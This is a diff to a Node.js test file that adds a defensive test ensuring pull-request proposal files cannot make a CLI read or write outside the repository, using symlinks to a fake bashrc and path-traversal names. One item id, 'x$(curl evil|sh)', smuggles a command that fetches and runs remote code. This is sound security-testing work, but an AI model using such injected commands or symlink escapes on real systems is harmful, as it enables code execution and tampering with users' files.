@@ -3,7 +3,7 @@
 import { test, before, after } from 'node:test';
 import assert from 'node:assert/strict';
 import { spawn } from 'node:child_process';
-import { existsSync, mkdtempSync, readdirSync, readFileSync, rmSync, writeFileSync } from 'node:fs';
+import { existsSync, mkdirSync, mkdtempSync, readdirSync, readFileSync, rmSync, symlinkSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { dirname, join } from 'node:path';
 import { BIN, TOOL_DIR, build, cacheEnv, cg, git, gitEnv, javaFile, write } from '../scenarios/build.mjs';
@@ -301,4 +301,37 @@ test('a version file changed by hand is refused, with its number', () => {
   const r = p('check');
   assert.equal(r.code, 1);
   assert.match(r.err, /v001: item e1 has an unknown edge kind: likes/);
+});
+
+test('proposal files from a pull request cannot make a command read or write outside the repository', () => {
+  const outside = join(root, 'outside');
+  mkdirSync(outside, { recursive: true });
+  const bashrc = join(outside, 'bashrc');
+  writeFileSync(bashrc, 'export A=1\n');
+  const proposals = join(repo, TOOL_DIR, 'proposals');
+  const p = (name, ...args) => cg(repo, 'proposal', ...args, '--repo', repo, '--name', name);
+
+  // notes.jsonl is a link to a file outside: a note must not go into it.
+  assert.equal(p('linked', 'save', '--file', versionFile('linked', [{ ...ADD, id: 'x$(curl evil|sh)' }]), '--note', 'n').code, 0);
+  symlinkSync(bashrc, join(proposals, 'linked/notes.jsonl'));
+  let r = p('linked', 'note', '--item', 'x$(curl evil|sh)', 'text');
+  assert.equal(r.code, 1);
+  assert.match(r.err, /notes\.jsonl is a symbolic link/);
+  assert.equal(readFileSync(bashrc, 'utf8'), 'export A=1\n', 'the file outside is the same');
+
+  // A proposal folder that is a link to a folder outside: no command writes there, and a timeline does not read it.
+  symlinkSync(outside, join(proposals, 'away'));
+  r = p('away', 'save', '--file', versionFile('away', [ADD]), '--note', 'n');
+  assert.equal(r.code, 1);
+  assert.match(r.err, /proposals\/away is a symbolic link/);
+  assert.deepEqual(readdirSync(outside).sort(), ['bashrc'], 'nothing written outside');
+
+  // A name that is not a folder name.
+  for (const bad of ['../../outside', '.hidden', 'a/b', '']) {
+    r = p(bad, 'save', '--file', versionFile('bad', [ADD]), '--note', 'n');
+    assert.equal(r.code, 1, `name ${JSON.stringify(bad)}`);
+    assert.match(r.err, /not a proposal name/);
+  }
+  rmSync(join(proposals, 'away'));
+  rmSync(join(proposals, 'linked'), { recursive: true });
 });
